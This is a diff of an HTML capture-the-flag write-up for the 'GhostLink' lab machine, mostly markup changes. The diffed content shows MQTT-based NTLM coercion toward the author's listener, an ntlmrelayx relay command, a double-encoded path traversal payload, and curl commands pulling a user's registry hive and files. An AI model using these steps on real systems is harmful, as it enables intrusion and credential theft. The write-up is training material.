@@ -7,18 +7,25 @@
   <meta name="keywords" content="GhostLink, HTB, MQTT, NTLM, ADCS, ESC11, Active Directory, Gogs, CVE-2025-8110, Windows" />
   <meta name="author" content="ANXS3C" />
   <title>GhostLink Machine Writeup - ANXS3C</title>
+  <link rel="preconnect" href="https://fonts.googleapis.com" />
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
   <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700;800;900&family=JetBrains+Mono:wght@400;600;700&display=swap" rel="stylesheet" />
   <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.0/css/all.min.css" />
   <link rel="stylesheet" href="../../../css/style.css" />
   <link rel="stylesheet" href="../../../css/writeup.css" />
-  <link rel="icon" href="data:image/svg+xml,<svg><text y='.9em' font-size='90'>🛡️ </text></svg>">
+  <script src="../../../js/writeup-enhancements.js" defer></script>
+  <link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'><text y='.9em' font-size='90'>🛡️</text></svg>" />
 </head>
 <body class="writeup-page">
+  <a href="#main" class="skip-link">Skip to content</a>
+
   <div class="cursor-dot" id="cursorDot"></div>
   <div class="cursor-ring" id="cursorRing"></div>
-  <div class="writeup-progress">
+
+  <div class="writeup-progress" role="progressbar" aria-label="Reading progress">
     <div class="progress-bar" id="writeupProgress"></div>
   </div>
+
   <nav class="navbar" id="navbar">
     <div class="container">
       <a href="../../../" class="logo"><span>🛡️ </span>ANXS<span>3C</span></a>
@@ -35,7 +42,8 @@
       </div>
     </div>
   </nav>
-  <div class="cyber-lines">
+
+  <div class="cyber-lines" aria-hidden="true">
     <div class="line"></div>
     <div class="line"></div>
     <div class="line"></div>
@@ -46,13 +54,14 @@
     <div class="line-vertical"></div>
     <div class="line-vertical"></div>
   </div>
+
   <main id="main">
     <div class="writeup-container">
       <header class="writeup-header">
         <div class="badge">Writeup</div>
         <h1>GhostLink <span class="highlight">Machine</span></h1>
         <p class="subtitle">
-          Full Active Directory compromise through MQTT enumeration, NTLM relay, path traversal, 
+          Full Active Directory compromise through MQTT enumeration, NTLM relay, path traversal,
           Gogs RCE (CVE-2025-8110), and ADCS ESC11 exploitation
         </p>
         <div class="writeup-meta">
@@ -61,58 +70,60 @@
           <span class="meta-tag"><i class="fas fa-calendar"></i> August 2026</span>
           <span class="meta-tag"><i class="fas fa-server"></i> AD</span>
           <span class="meta-tag"><i class="fas fa-clock"></i> + 6 hours</span>
-          <span class="meta-tag"><i class="fab fa-github"></i> <a href="https://github.com/anxs3c" target="_blank">GitHub</a></span>
+          <span class="meta-tag"><i class="fab fa-github"></i> <a href="https://github.com/anxs3c" target="_blank" rel="noopener">GitHub</a></span>
         </div>
       </header>
+
       <nav class="toc" aria-label="Table of Contents">
         <div class="toc-header">
-          <i class="fas fa-list"></i>
+          <i class="fas fa-list" aria-hidden="true"></i>
           <h3>Contents</h3>
         </div>
         <ul class="toc-grid">
           <li><a href="#about">About Target</a></li>
-          <li><a href="#phase1">Phase 1: Reconnaissance</a></li>
-          <li><a href="#phase2">Phase 2: Enumeration</a></li>
-          <li><a href="#phase3">Phase 3: Initial Access</a></li>
-          <li><a href="#phase4">Phase 4: Foothold</a></li>
-          <li><a href="#phase5">Phase 5: Lateral Movement</a></li>
-          <li><a href="#phase6">Phase 6: Privilege Escalation</a></li>
+          <li><a href="#phase1">Phase 1 - Reconnaissance</a></li>
+          <li><a href="#phase2">Phase 2 - Enumeration</a></li>
+          <li><a href="#phase3">Phase 3 - Initial Access</a></li>
+          <li><a href="#phase4">Phase 4 - Foothold</a></li>
+          <li><a href="#phase5">Phase 5 - Lateral Movement</a></li>
+          <li><a href="#phase6">Phase 6 - Privilege Escalation</a></li>
         </ul>
       </nav>
-      <div class="writeup-body">
+
+      <article class="writeup-body">
         <h2 id="about">About Target</h2>
 
         <div class="info-box">
-          <strong>Target Information:</strong><br>
-          <strong>Target:</strong> <code>10.129.10.116</code><br>
-          <strong>Domain:</strong> <code>ghostlink.htb</code><br>
-          <strong>Domain Controller:</strong> <code>dc01.ghostlink.htb</code><br>
+          <strong>Target Information:</strong><br />
+          <strong>Target:</strong> <code>10.129.10.116</code><br />
+          <strong>Domain:</strong> <code>ghostlink.htb</code><br />
+          <strong>Domain Controller:</strong> <code>dc01.ghostlink.htb</code><br />
           <strong>Server Time:</strong> <code>2026-07-30 08:57:47Z</code>
         </div>
 
         <p>
-          Ghostlink is a <strong>Hard</strong> difficulty Windows machine featuring an Active Directory 
-          domain controller and a web server. Enumeration reveals a critical <strong>MQTT</strong> service 
-          used for node tracking, which exposes two internal hosts: a secure file sharing app and a 
+          Ghostlink is a <strong>Hard</strong> difficulty Windows machine featuring an Active Directory
+          domain controller and a web server. Enumeration reveals a critical <strong>MQTT</strong> service
+          used for node tracking, which exposes two internal hosts: a secure file sharing app and a
           <strong>Gogs</strong> code host.
         </p>
 
         <p>
-          The attacker modifies the MQTT health check to trigger <strong>NTLM authentication</strong>, 
-          relaying credentials to authenticate as the <code>svc_canary</code> service account. Using this 
-          authentication, the attacker exploits a double URL-encoded path traversal vulnerability to 
+          The attacker modifies the MQTT health check to trigger <strong>NTLM authentication</strong>,
+          relaying credentials to authenticate as the <code>svc_canary</code> service account. Using this
+          authentication, the attacker exploits a double URL-encoded path traversal vulnerability to
           exfiltrate the service account's <code>ntuser.dat</code> file.
         </p>
 
         <p>
-          Analysis of the registry hive reveals a recent document for <code>db.zip</code>, containing 
-          <strong>KeePass</strong> credentials for the Gogs application. These credentials are then 
+          Analysis of the registry hive reveals a recent document for <code>db.zip</code>, containing
+          <strong>KeePass</strong> credentials for the Gogs application. These credentials are then
           leveraged to exploit an <strong>RCE vulnerability CVE-2025-8110</strong> in Gogs to obtain a foothold.
         </p>
 
         <p>
-          Once on the system, the attacker cracks a Gogs hash to log in as the local user 
-          <code>nvirelli</code>. Finally, the <strong>ESC11</strong> vulnerability in ADCS allows the 
+          Once on the system, the attacker cracks a Gogs hash to log in as the local user
+          <code>nvirelli</code>. Finally, the <strong>ESC11</strong> vulnerability in ADCS allows the
           attacker to request a Domain Controller certificate and compromise the domain.
         </p>
 
@@ -128,7 +139,7 @@
           </ol>
         </div>
 
-        <h2 id="phase1">Phase 1: Reconnaissance</h2>
+        <h2 id="phase1">Phase 1 - Reconnaissance</h2>
 
         <h3>Initial Scan</h3>
 
@@ -136,15 +147,16 @@
           I first performed an initial active reconnaissance using <code>nmap</code> scanning on the target:
         </p>
 
-        <pre data-language="bash"><code><span class="prompt">$</span> <span class="function">nmap</span> <span class="operator">-</span><span class="variable">vv</span> <span class="operator">-</span><span class="variable">Pn</span> <span class="operator">-</span><span class="variable">sV</span> <span class="operator">-</span><span class="variable">sC</span> <span class="operator">-</span><span class="variable">p</span><span class="operator">-</span> <span class="number">10.129</span>.<span class="number">1.70</span></code></pre>
+        <pre data-lang="bash"><code>nmap -vv -Pn -sV -sC -p- 10.129.1.70</code></pre>
 
         <p>
-          The scan identified a Windows host exposing several services commonly associated with an 
+          The scan identified a Windows host exposing several services commonly associated with an
           Active Directory environment.
         </p>
 
         <div class="table-wrapper">
           <table>
+            <caption>Open ports and running services</caption>
             <thead>
               <tr>
                 <th>Port</th>
@@ -175,50 +187,50 @@
         </div>
 
         <div class="warning-box">
-          <strong>Key Findings:</strong><br>
-          The presence of Kerberos (88), LDAP/LDAPS (389/636), Global Catalog (3268/3269), SMB (445), 
-          and DNS (53) strongly indicates that the target is an <strong>Active Directory Domain Controller</strong>.<br><br>
-          <strong>Host:</strong> <code>DC01</code><br>
+          <strong>Key Findings:</strong><br />
+          The presence of Kerberos (88), LDAP/LDAPS (389/636), Global Catalog (3268/3269), SMB (445),
+          and DNS (53) strongly indicates that the target is an <strong>Active Directory Domain Controller</strong>.<br /><br />
+          <strong>Host:</strong> <code>DC01</code><br />
           <strong>Domain:</strong> <code>ghostlink.htb</code>
         </div>
 
         <p>
-          The web server on port 80 exposes an <strong>IIS 10.0</strong> instance with the title 
+          The web server on port 80 exposes an <strong>IIS 10.0</strong> instance with the title
           <em>"Ghost Protocol Zero"</em>.
         </p>
 
         <div class="info-box">
-          <strong>MQTT Discovery:</strong><br>
-          Another interesting finding is the <strong>MQTT</strong> service on port <code>1883</code>. 
-          Nmap was able to retrieve <code>$SYS</code> broker information without authentication, 
-          with the output showing clients connecting with username: <code>"(null)"</code>.<br><br>
-          This may indicate that the MQTT broker permits <strong>unauthenticated connections</strong> 
+          <strong>MQTT Discovery:</strong><br />
+          Another interesting finding is the <strong>MQTT</strong> service on port <code>1883</code>.
+          Nmap was able to retrieve <code>$SYS</code> broker information without authentication,
+          with the output showing clients connecting with username: <code>"(null)"</code>.<br /><br />
+          This may indicate that the MQTT broker permits <strong>unauthenticated connections</strong>
           and is therefore worth investigating further.
         </div>
 
         <p>
-          SMB signing is reported as <strong>enabled and required</strong>, which makes common SMB relay 
+          SMB signing is reported as <strong>enabled and required</strong>, which makes common SMB relay
           attacks less immediately promising.
         </p>
 
         <p>
-          The next logical phase is <strong>enumeration</strong>, rather than immediately attempting 
-          exploitation. I will investigate DNS, SMB, LDAP/AD, HTTP, and MQTT, with particular attention 
+          The next logical phase is <strong>enumeration</strong>, rather than immediately attempting
+          exploitation. I will investigate DNS, SMB, LDAP/AD, HTTP, and MQTT, with particular attention
           to information disclosure and possible unauthenticated access.
         </p>
 
-        <h2 id="phase2">Phase 2: Enumeration</h2>
+        <h2 id="phase2">Phase 2 - Enumeration</h2>
 
         <p>
-          During the Reconnaissance phase, I noticed that the target exposed several services commonly 
-          associated with a Windows Active Directory environment, including Kerberos on port <code>88</code>, 
-          LDAP on ports <code>389/636</code>, SMB on port <code>445</code>, Global Catalog LDAP on ports 
+          During the Reconnaissance phase, I noticed that the target exposed several services commonly
+          associated with a Windows Active Directory environment, including Kerberos on port <code>88</code>,
+          LDAP on ports <code>389/636</code>, SMB on port <code>445</code>, Global Catalog LDAP on ports
           <code>3268/3269</code>, and WinRM on port <code>5985</code>.
         </p>
 
         <p>
-          More importantly, I noticed that the target exposed the <strong>MQTT</strong> protocol on port 
-          <code>1883</code>. MQTT (Message Queuing Telemetry Transport) is a lightweight messaging 
+          More importantly, I noticed that the target exposed the <strong>MQTT</strong> protocol on port
+          <code>1883</code>. MQTT (Message Queuing Telemetry Transport) is a lightweight messaging
           protocol commonly used in <strong>IoT</strong> (Internet of Things) environments.
         </p>
 
@@ -226,62 +238,69 @@
 
         <p>I installed and executed <strong>mqttui</strong> to enumerate the MQTT broker:</p>
 
-        <pre data-language="bash"><code><span class="prompt">$</span> <span class="function">sudo</span> <span class="function">apt</span> <span class="function">update</span> <span class="operator">&amp;&amp;</span> <span class="function">sudo</span> <span class="function">apt</span> <span class="function">upgrade</span> <span class="operator">-</span><span class="variable">y</span> <span class="operator">&amp;&amp;</span> <span class="function">sudo</span> <span class="function">apt</span> <span class="function">install</span> <span class="variable">cargo</span>
-<span class="prompt">$</span> <span class="function">cargo</span> <span class="function">install</span> <span class="operator">--</span><span class="variable">git</span> <span class="variable">https</span>://<span class="variable">github</span>.<span class="variable">com</span>/<span class="variable">EdJoPaTo</span>/<span class="variable">mqttui</span>.<span class="variable">git</span>
+        <pre data-lang="bash"><code>sudo apt update &amp;&amp; sudo apt upgrade -y &amp;&amp; sudo apt install cargo
+cargo install --git https://github.com/EdJoPaTo/mqttui.git
 
-<span class="prompt">$</span> <span class="function">mqttui</span> <span class="operator">-</span><span class="variable">b</span> <span class="variable">mqtt</span>://<span class="variable">ghostlink</span>.<span class="variable">htb</span></code></pre>
+mqttui -b mqtt://ghostlink.htb</code></pre>
 
-        <div style="text-align: center; margin: 20px 0;">
-          <img src="./img/mqtt1.png" alt="MQTT Enumeration 1" style="max-width: 95%; border-radius: 8px; border: 1px solid var(--border-color);" />
-        </div>
+        <figure>
+          <img src="./imgs/mqtt1.png" alt="MQTT Enumeration 1" />
+          <figcaption>MQTT enumeration - part 1</figcaption>
+        </figure>
 
-        <div style="text-align: center; margin: 20px 0;">
-          <img src="./img/mqtt2.png" alt="MQTT Enumeration 2" style="max-width: 95%; border-radius: 8px; border: 1px solid var(--border-color);" />
-        </div>
+        <figure>
+          <img src="./imgs/mqtt2.png" alt="MQTT Enumeration 2" />
+          <figcaption>MQTT enumeration - part 2</figcaption>
+        </figure>
 
-        <div style="text-align: center; margin: 20px 0;">
-          <img src="./img/mqtt3.png" alt="MQTT Enumeration 3" style="max-width: 95%; border-radius: 8px; border: 1px solid var(--border-color);" />
-        </div>
+        <figure>
+          <img src="./imgs/mqtt3.png" alt="MQTT Enumeration 3" />
+          <figcaption>MQTT enumeration - part 3</figcaption>
+        </figure>
 
-        <pre data-language="bash"><code><span class="prompt">$</span> <span class="function">mqttui</span> <span class="operator">-</span><span class="variable">b</span> <span class="variable">mqtt</span>://<span class="variable">ghostlink</span>.<span class="variable">htb</span> <span class="operator">-</span><span class="variable">r</span></code></pre>
+        <pre data-lang="bash"><code>mqttui -b mqtt://ghostlink.htb -r</code></pre>
 
-        <div style="text-align: center; margin: 20px 0;">
-          <img src="./img/mqtt4.png" alt="MQTT Enumeration 4" style="max-width: 95%; border-radius: 8px; border: 1px solid var(--border-color);" />
-        </div>
+        <figure>
+          <img src="./imgs/mqtt4.png" alt="MQTT Enumeration 4" />
+          <figcaption>MQTT enumeration - part 4</figcaption>
+        </figure>
 
-        <div style="text-align: center; margin: 20px 0;">
-          <img src="./img/mqtt5.png" alt="MQTT Enumeration 5" style="max-width: 95%; border-radius: 8px; border: 1px solid var(--border-color);" />
-        </div>
+        <figure>
+          <img src="./imgs/mqtt5.png" alt="MQTT Enumeration 5" />
+          <figcaption>MQTT enumeration - part 5</figcaption>
+        </figure>
 
         <p>
-          By enumerating the available MQTT topics, I found that the broker was tracking nodes within 
-          the internal infrastructure. Among the information exposed by these topics were references to 
+          By enumerating the available MQTT topics, I found that the broker was tracking nodes within
+          the internal infrastructure. Among the information exposed by these topics were references to
           internal hosts such as:
         </p>
 
         <div class="highlight-box">
-          <code>gpz-op26-secure.ghostlink.htb</code><br>
+          <code>gpz-op26-secure.ghostlink.htb</code><br />
           <code>gpz-op26-toolkits.ghostlink.htb</code>
         </div>
 
         <p>
-          I added these to my <code>/etc/hosts</code> file and navigated to the discovered hosts. The 
-          first host presented a <strong>secure file sharing application</strong>, while the second hosted 
+          I added these to my <code>/etc/hosts</code> file and navigated to the discovered hosts. The
+          first host presented a <strong>secure file sharing application</strong>, while the second hosted
           a <strong>Gogs</strong> instance - a self-hosted Git service.
         </p>
 
-        <div style="text-align: center; margin: 20px 0;">
-          <img src="./img/gpz-op26-secure.ghostlink.htb1.png" alt="Secure File Sharing App" style="max-width: 95%; border-radius: 8px; border: 1px solid var(--border-color);" />
-        </div>
+        <figure>
+          <img src="./imgs/gpz-op26-secure.ghostlink.htb1.png" alt="Secure File Sharing App" />
+          <figcaption>Secure file sharing application</figcaption>
+        </figure>
 
-        <div style="text-align: center; margin: 20px 0;">
-          <img src="./img/gpz-op26-toolkits.ghostlink.htb1.png" alt="Gogs Instance" style="max-width: 95%; border-radius: 8px; border: 1px solid var(--border-color);" />
-        </div>
+        <figure>
+          <img src="./imgs/gpz-op26-toolkits.ghostlink.htb1.png" alt="Gogs Instance" />
+          <figcaption>Gogs instance</figcaption>
+        </figure>
 
         <h3>Gogs Version Identification</h3>
 
         <p>
-          Through analysis of the Gogs instance at <code>http://gpz-op26-toolkits.ghostlink.htb</code>, 
+          Through analysis of the Gogs instance at <code>http://gpz-op26-toolkits.ghostlink.htb</code>,
           I located a commit hash within the JavaScript source:
         </p>
 
@@ -289,49 +308,53 @@
           <code>5084b4a9b77a506f5e287e82e945e1c6882b827a</code>
         </div>
 
-        <div style="text-align: center; margin: 20px 0;">
-          <img src="./img/js-gogs-hash-filename.png" alt="Gogs JS Hash" style="max-width: 95%; border-radius: 8px; border: 1px solid var(--border-color);" />
-        </div>
+        <figure>
+          <img src="./imgs/js-gogs-hash-filename.png" alt="Gogs JS Hash" />
+          <figcaption>Commit hash found in the JS source</figcaption>
+        </figure>
 
         <p>
-          I navigated to the corresponding commit in the official Gogs repository and identified the 
-          version as <strong><code>0.13.3</code></strong>. Searching for vulnerabilities in this version 
+          I navigated to the corresponding commit in the official Gogs repository and identified the
+          version as <strong><code>0.13.3</code></strong>. Searching for vulnerabilities in this version
           yielded <strong>CVE-2025-8110</strong>, an authenticated remote code execution vulnerability.
         </p>
 
-        <div style="text-align: center; margin: 20px 0;">
-          <img src="./img/gogs-commits.png" alt="Gogs Commits" style="max-width: 95%; border-radius: 8px; border: 1px solid var(--border-color);" />
-        </div>
+        <figure>
+          <img src="./imgs/gogs-commits.png" alt="Gogs Commits" />
+          <figcaption>Gogs commits</figcaption>
+        </figure>
 
-        <div style="text-align: center; margin: 20px 0;">
-          <img src="./img/commit-5084b4a9b77a506f5e287e82e945e1c6882b827a.png" alt="Gogs Commit Details" style="max-width: 95%; border-radius: 8px; border: 1px solid var(--border-color);" />
-        </div>
+        <figure>
+          <img src="./imgs/commit-5084b4a9b77a506f5e287e82e945e1c6882b827a.png" alt="Gogs Commit Details" />
+          <figcaption>Commit 5084b4a9 details</figcaption>
+        </figure>
 
-        <div style="text-align: center; margin: 20px 0;">
-          <img src="./img/cve-searching.png" alt="CVE Searching" style="max-width: 95%; border-radius: 8px; border: 1px solid var(--border-color);" />
-        </div>
+        <figure>
+          <img src="./imgs/cve-searching.png" alt="CVE Searching" />
+          <figcaption>CVE search results</figcaption>
+        </figure>
 
         <div class="warning-box">
-          <strong>CVE-2025-8110:</strong><br>
-          Authenticated Remote Code Execution vulnerability in Gogs version <code>0.13.3</code>.<br><br>
-          <strong>References:</strong><br>
-          <a href="https://www.cve.org/CVERecord?id=CVE-2025-8110" target="_blank">CVE Record</a> ·
-          <a href="https://nvd.nist.gov/vuln/detail/CVE-2025-8110" target="_blank">NIST NVD</a> ·
-          <a href="https://github.com/zAbuQasem/gogs-CVE-2025-8110" target="_blank">Exploit PoC</a> ·
-          <a href="https://www.wiz.io/blog/wiz-research-gogs-cve-2025-8110-rce-exploit" target="_blank">Wiz Research</a>
+          <strong>CVE-2025-8110:</strong><br />
+          Authenticated Remote Code Execution vulnerability in Gogs version <code>0.13.3</code>.<br /><br />
+          <strong>References:</strong><br />
+          <a href="https://www.cve.org/CVERecord?id=CVE-2025-8110" target="_blank" rel="noopener">CVE Record</a> ·
+          <a href="https://nvd.nist.gov/vuln/detail/CVE-2025-8110" target="_blank" rel="noopener">NIST NVD</a> ·
+          <a href="https://github.com/zAbuQasem/gogs-CVE-2025-8110" target="_blank" rel="noopener">Exploit PoC</a> ·
+          <a href="https://www.wiz.io/blog/wiz-research-gogs-cve-2025-8110-rce-exploit" target="_blank" rel="noopener">Wiz Research</a>
         </div>
 
-        <h2 id="phase3">Phase 3: Initial Access</h2>
+        <h2 id="phase3">Phase 3 - Initial Access</h2>
 
         <h3>Health-Check URL Manipulation</h3>
 
         <p>
-          Since I did not have valid credentials for the Gogs application yet, I temporarily put the 
+          Since I did not have valid credentials for the Gogs application yet, I temporarily put the
           Gogs RCE aside and returned to the MQTT service for further enumeration.
         </p>
 
         <p>
-          I inspected the <code>secureshare/healthcheck</code> topic and found that the health-check 
+          I inspected the <code>secureshare/healthcheck</code> topic and found that the health-check
           contained the following URL:
         </p>
 
@@ -340,39 +363,42 @@
         </div>
 
         <p>
-          I noticed that the URL field was <strong>user-controllable</strong> through MQTT. I then 
+          I noticed that the URL field was <strong>user-controllable</strong> through MQTT. I then
           modified the health-check URL to point to my <strong>Responder</strong> listener:
         </p>
 
-        <pre data-language="json"><code><span class="operator">{</span>
-    <span class="string">"timestamp"</span>: <span class="string">"2026-17-08-15:56:39"</span>,
-    <span class="string">"node"</span>: <span class="string">"node-6"</span>,
-    <span class="string">"telemetry"</span>: <span class="operator">{</span>
-        <span class="string">"healthy"</span>: <span class="boolean">true</span>,
-        <span class="string">"url"</span>: <span class="string">"http://10.10.14.149"</span>,
-        <span class="string">"lastCheckSecAgo"</span>: <span class="number">3</span>,
-        <span class="string">"responseCode"</span>: <span class="string">"200"</span>,
-        <span class="string">"ip"</span>: <span class="string">"172.16.20.10"</span>
-    <span class="operator">}</span>
-<span class="operator">}</span></code></pre>
+        <pre data-lang="json"><code>{
+    "timestamp": "2026-17-08-15:56:39",
+    "node": "node-6",
+    "telemetry": {
+        "healthy": true,
+        "url": "http://10.10.14.149",
+        "lastCheckSecAgo": 3,
+        "responseCode": "200",
+        "ip": "172.16.20.10"
+    }
+}</code></pre>
 
-        <div style="text-align: center; margin: 20px 0;">
-          <img src="./img/mqtt-secureshare-jsonValues.png" alt="MQTT JSON Values" style="max-width: 95%; border-radius: 8px; border: 1px solid var(--border-color);" />
-        </div>
+        <figure>
+          <img src="./imgs/mqtt-secureshare-jsonValues.png" alt="MQTT JSON Values" />
+          <figcaption>Original MQTT JSON values</figcaption>
+        </figure>
 
-        <div style="text-align: center; margin: 20px 0;">
-          <img src="./img/modifiedValue.png" alt="Modified MQTT Value" style="max-width: 95%; border-radius: 8px; border: 1px solid var(--border-color);" />
-        </div>
+        <figure>
+          <img src="./imgs/modifiedValue.png" alt="Modified MQTT Value" />
+          <figcaption>Modified MQTT value</figcaption>
+        </figure>
 
         <p>I published the modified message back to the same MQTT topic while running Responder:</p>
 
-        <div style="text-align: center; margin: 20px 0;">
-          <img src="./img/mqtt-publish-newvalue.png" alt="MQTT Publish" style="max-width: 95%; border-radius: 8px; border: 1px solid var(--border-color);" />
-        </div>
+        <figure>
+          <img src="./imgs/mqtt-publish-newvalue.png" alt="MQTT Publish" />
+          <figcaption>Publishing the modified MQTT message</figcaption>
+        </figure>
 
         <p>
-          After the health-check was triggered, I received an HTTP connection from the internal host. 
-          The service attempted to authenticate to my listener using <strong>NTLM</strong>, revealing the 
+          After the health-check was triggered, I received an HTTP connection from the internal host.
+          The service attempted to authenticate to my listener using <strong>NTLM</strong>, revealing the
           account:
         </p>
 
@@ -380,67 +406,73 @@
           <code>ghostlink\svc_canary</code>
         </div>
 
-        <div style="text-align: center; margin: 20px 0;">
-          <img src="./img/responder1.png" alt="Responder Capture" style="max-width: 95%; border-radius: 8px; border: 1px solid var(--border-color);" />
-        </div>
+        <figure>
+          <img src="./imgs/responder1.png" alt="Responder Capture" />
+          <figcaption>Responder capture</figcaption>
+        </figure>
 
-        <div style="text-align: center; margin: 20px 0;">
-          <img src="./img/ntlm1.png" alt="NTLM Capture" style="max-width: 95%; border-radius: 8px; border: 1px solid var(--border-color);" />
-        </div>
+        <figure>
+          <img src="./imgs/ntlm1.png" alt="NTLM Capture" />
+          <figcaption>NTLM authentication captured</figcaption>
+        </figure>
 
         <p>
-          This confirmed that I could coerce the <code>svc_canary</code> service account into performing 
+          This confirmed that I could coerce the <code>svc_canary</code> service account into performing
           an <strong>NTLM authentication</strong> request to a host under my control.
         </p>
 
         <h3>NTLM Relay</h3>
 
         <p>
-          Since the <code>svc_canary</code> <strong>NTLMv2 hash</strong> was not crackable with the 
+          Since the <code>svc_canary</code> <strong>NTLMv2 hash</strong> was not crackable with the
           available wordlist, I decided to use an <strong>NTLM relay</strong> instead.
         </p>
 
         <p>
-          I configured <code>ntlmrelayx</code> to listen on port 7373, relay the authentication to 
-          <code>gpz-op26-secure.ghostlink.htb</code>, and expose the successful relay through a 
+          I configured <code>ntlmrelayx</code> to listen on port 7373, relay the authentication to
+          <code>gpz-op26-secure.ghostlink.htb</code>, and expose the successful relay through a
           <strong>SOCKS proxy</strong>:
         </p>
 
-        <div style="text-align: center; margin: 20px 0;">
-          <img src="./img/newvalueport.png" alt="New Value Port" style="max-width: 95%; border-radius: 8px; border: 1px solid var(--border-color);" />
-        </div>
+        <figure>
+          <img src="./imgs/newvalueport.png" alt="New Value Port" />
+          <figcaption>Updated MQTT value with new port</figcaption>
+        </figure>
 
-        <div style="text-align: center; margin: 20px 0;">
-          <img src="./img/impacket-ntlmrelayx1.png" alt="NTLMRelayx 1" style="max-width: 95%; border-radius: 8px; border: 1px solid var(--border-color);" />
-        </div>
+        <figure>
+          <img src="./imgs/impacket-ntlmrelayx1.png" alt="NTLMRelayx 1" />
+          <figcaption>ntlmrelayx - part 1</figcaption>
+        </figure>
 
-        <div style="text-align: center; margin: 20px 0;">
-          <img src="./img/impacket-ntlmrelayx2.png" alt="NTLMRelayx 2" style="max-width: 95%; border-radius: 8px; border: 1px solid var(--border-color);" />
-        </div>
+        <figure>
+          <img src="./imgs/impacket-ntlmrelayx2.png" alt="NTLMRelayx 2" />
+          <figcaption>ntlmrelayx - part 2</figcaption>
+        </figure>
 
-        <div style="text-align: center; margin: 20px 0;">
-          <img src="./img/impacket-ntlmrelayx3.png" alt="NTLMRelayx 3" style="max-width: 95%; border-radius: 8px; border: 1px solid var(--border-color);" />
-        </div>
+        <figure>
+          <img src="./imgs/impacket-ntlmrelayx3.png" alt="NTLMRelayx 3" />
+          <figcaption>ntlmrelayx - part 3</figcaption>
+        </figure>
 
         <div class="info-box">
-          <strong>Relay Command:</strong><br>
+          <strong>Relay Command:</strong><br />
           <code>ntlmrelayx.py -t http://gpz-op26-secure.ghostlink.htb -socks -smb2support</code>
         </div>
 
         <p>
-          The <code>GHOSTLINK/SVC_CANARY</code> connection to <code>gpz-op26-secure.ghostlink.htb</code> 
+          The <code>GHOSTLINK/SVC_CANARY</code> connection to <code>gpz-op26-secure.ghostlink.htb</code>
           was listed, allowing me to access the application through the authenticated relay session.
         </p>
 
         <h3>Path Traversal Vulnerability</h3>
 
         <p>
-          With authenticated access, I discovered a <strong>double URL-encoded path traversal</strong> 
+          With authenticated access, I discovered a <strong>double URL-encoded path traversal</strong>
           vulnerability in the <code>/api/download/</code> endpoint.
         </p>
 
         <h4>Test Request:</h4>
-        <pre><code>/api/download/C:%252fWindows%252fSystem32%252fdrivers%252fetc%252fhosts</code></pre>
+        <pre data-lang="text"><code>/api/download/C:%252fWindows%252fSystem32%252fdrivers%252fetc%252fhosts</code></pre>
 
         <h3>Extracting NTUSER.DAT</h3>
 
@@ -448,14 +480,14 @@
           I downloaded the service account's <strong>registry hive</strong>:
         </p>
 
-        <pre data-language="bash"><code><span class="prompt">$</span> <span class="function">proxychains4</span> <span class="operator">-</span><span class="variable">q</span> <span class="function">curl</span> <span class="variable">http</span>://<span class="variable">gpz</span><span class="operator">-</span><span class="variable">op26</span><span class="operator">-</span><span class="variable">secure</span>.<span class="variable">ghostlink</span>.<span class="variable">htb</span>/<span class="variable">api</span>/<span class="variable">download</span>/<span class="variable">C</span>:%<span class="variable">252fUsers</span>%<span class="variable">252fsvc_canary</span>%<span class="variable">252fNTUSER</span>.<span class="variable">DAT</span> --<span class="variable">output</span> <span class="variable">NTUSER</span>.<span class="variable">DAT</span></code></pre>
+        <pre data-lang="bash"><code>proxychains4 -q curl http://gpz-op26-secure.ghostlink.htb/api/download/C:%252fUsers%252fsvc_canary%252fNTUSER.DAT --output NTUSER.DAT</code></pre>
 
         <p>
-          Using <code>ntuser_parser.py</code>, I discovered a recent document reference to 
+          Using <code>ntuser_parser.py</code>, I discovered a recent document reference to
           <code>db.zip</code>:
         </p>
 
-        <pre data-language="bash"><code><span class="prompt">$</span> <span class="function">python3</span> <span class="variable">ntuser_parser</span>.<span class="variable">py</span> --<span class="variable">hive</span> <span class="variable">NTUSER</span>.<span class="variable">DAT</span></code></pre>
+        <pre data-lang="bash"><code>python3 ntuser_parser.py --hive NTUSER.DAT</code></pre>
 
         <h3>Finding db.zip Location</h3>
 
@@ -463,21 +495,21 @@
           The <code>.lnk</code> file revealed the complete path:
         </p>
 
-        <pre data-language="bash"><code><span class="prompt">$</span> <span class="function">proxychains4</span> <span class="operator">-</span><span class="variable">q</span> <span class="function">curl</span> <span class="variable">http</span>://<span class="variable">gpz</span><span class="operator">-</span><span class="variable">op26</span><span class="operator">-</span><span class="variable">secure</span>.<span class="variable">ghostlink</span>.<span class="variable">htb</span>/<span class="variable">api</span>/<span class="variable">download</span>/<span class="variable">C</span>:%<span class="variable">252fUsers</span>%<span class="variable">252fsvc_canary</span>%<span class="variable">252fAppData</span>%<span class="variable">252fRoaming</span>%<span class="variable">252fMicrosoft</span>%<span class="variable">252fWindows</span>%<span class="variable">252fRecent</span>%<span class="variable">252fdb</span>.<span class="variable">zip</span>.<span class="variable">lnk</span> --<span class="variable">output</span> <span class="variable">db</span>.<span class="variable">zip</span>.<span class="variable">lnk</span></code></pre>
+        <pre data-lang="bash"><code>proxychains4 -q curl http://gpz-op26-secure.ghostlink.htb/api/download/C:%252fUsers%252fsvc_canary%252fAppData%252fRoaming%252fMicrosoft%252fWindows%252fRecent%252fdb.zip.lnk --output db.zip.lnk</code></pre>
 
         <div class="info-box">
-          <strong>LnkParse3 Output:</strong><br>
+          <strong>LnkParse3 Output:</strong><br />
           <code>Local base path: C:\Users\svc_canary\Documents\Operations\Management\db.zip</code>
         </div>
 
         <h3>Retrieving and Opening db.zip</h3>
 
-        <pre data-language="bash"><code><span class="prompt">$</span> <span class="function">proxychains4</span> <span class="operator">-</span><span class="variable">q</span> <span class="function">curl</span> <span class="variable">http</span>://<span class="variable">gpz</span><span class="operator">-</span><span class="variable">op26</span><span class="operator">-</span><span class="variable">secure</span>.<span class="variable">ghostlink</span>.<span class="variable">htb</span>/<span class="variable">api</span>/<span class="variable">download</span>/<span class="variable">C</span>:%<span class="variable">252fUsers</span>%<span class="variable">252fsvc_canary</span>%<span class="variable">252fDocuments</span>%<span class="variable">252fOperations</span>%<span class="variable">252fManagement</span>%<span class="variable">252fdb</span>.<span class="variable">zip</span> --<span class="variable">output</span> <span class="variable">db</span>.<span class="variable">zip</span>
